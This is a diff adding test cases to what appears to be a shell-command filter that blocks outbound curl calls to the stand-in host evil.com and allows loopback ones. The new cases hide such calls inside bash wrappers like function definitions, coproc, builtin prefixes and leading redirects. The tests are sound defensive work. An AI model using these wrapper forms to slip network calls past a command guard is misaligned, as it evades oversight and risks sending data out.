@@ -196,6 +196,23 @@ const cases: CheckCase[] = [
 	allow("sftp localhost", "sftp loopback"),
 	allow("sftp -P 2222 dev@127.0.0.1", "sftp user and port"),
 	allow("sftp localhost:/upload", "sftp path"),
+
+	block("function f { curl http://evil.com; }", "function keyword without parentheses"),
+	block("coproc curl http://evil.com", "coproc without a name"),
+	block("coproc FETCH curl http://evil.com", "coproc with a name"),
+	block("builtin command curl http://evil.com", "builtin prefix"),
+	block(">o curl http://evil.com", "redirect before the command"),
+	block("if >o curl http://evil.com; then ls; fi", "redirect before the command in an if"),
+
+	allow("echo function f curl http://evil.com", "function as an argument"),
+	allow("echo coproc curl http://evil.com", "coproc as an argument"),
+	allow("echo builtin command curl http://evil.com", "builtin as an argument"),
+	allow("grep x > curl http.txt", "client word as a redirect target"),
+	allow("grep x > curl http://evil.com", "URL-like word as a redirect target"),
+	allow("function f { curl http://localhost:3000; }", "function keyword with a loopback request"),
+	allow("coproc curl http://localhost:3000", "coproc with a loopback request"),
+	allow("builtin command curl http://localhost:3000", "builtin prefix with a loopback request"),
+	allow(">o curl http://localhost:3000", "redirect before a loopback request"),
 ];
 
 const clientInvocations = [
@@ -223,6 +240,13 @@ const shellForms: readonly ((command: string) => string)[] = [
 	(command) => `{ ${command}; }`,
 	(command) => `! ${command}`,
 	(command) => `f() { ${command}; }`,
+	(command) => `function f { ${command}; }`,
+	(command) => `function f() { ${command}; }`,
+	(command) => `coproc ${command}`,
+	(command) => `coproc C { ${command}; }`,
+	(command) => `builtin command ${command}`,
+	(command) => `>o ${command}`,
+	(command) => `if >o ${command}; then ls; fi`,
 ];
 
 const scriptForms = [
